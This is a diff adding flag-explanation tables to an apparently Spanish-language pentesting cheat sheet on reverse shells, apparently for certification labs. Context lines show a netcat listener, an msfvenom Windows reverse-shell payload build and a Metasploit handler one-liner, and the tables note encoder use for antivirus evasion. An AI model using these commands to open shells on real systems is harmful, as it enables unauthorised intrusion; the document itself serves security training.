@@ -22,6 +22,17 @@ nc -lvnp $LPORT
 # varios a la vez: tmux (Ctrl+b " para dividir)
 ```
 
+**Opciones de netcat:**
+
+| Opción | Origen | Qué hace |
+|--------|--------|----------|
+| `-l` | *listen* | modo escucha |
+| `-v` | *verbose* | muestra detalle de la conexión |
+| `-n` | *numeric* | no resuelve DNS (más rápido) |
+| `-p` | *port* | puerto |
+| `-lvnp` | (combinado) | escucha + verbose + sin DNS + puerto |
+| `rlwrap` | — | añade historial y flechas a la shell recibida |
+
 ## 2. Reverse shells en la víctima
 
 ### Linux
@@ -59,6 +70,16 @@ msfvenom -p windows/x64/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f msi  -o r
 # Handler (no gasta el "comodín" Meterpreter si el payload es shell_reverse_tcp, no meterpreter)
 msfconsole -q -x "use multi/handler; set payload windows/x64/shell_reverse_tcp; set LHOST $LHOST; set LPORT $LPORT; run"
 ```
+
+**Opciones de msfvenom:**
+
+| Opción | Origen | Qué hace |
+|--------|--------|----------|
+| `-p` | *payload* | el payload a generar |
+| `LHOST` / `LPORT` | *local host/port* | IP y puerto de tu Kali (el listener) |
+| `-f` | *format* | formato de salida (`exe`, `elf`, `raw`, `aspx`, `war`, `msi`) |
+| `-o` | *output* | fichero de salida |
+| `-e` | *encoder* | codificador (evasión de AV) |
 
 ## 4. Estabilizar a TTY
 
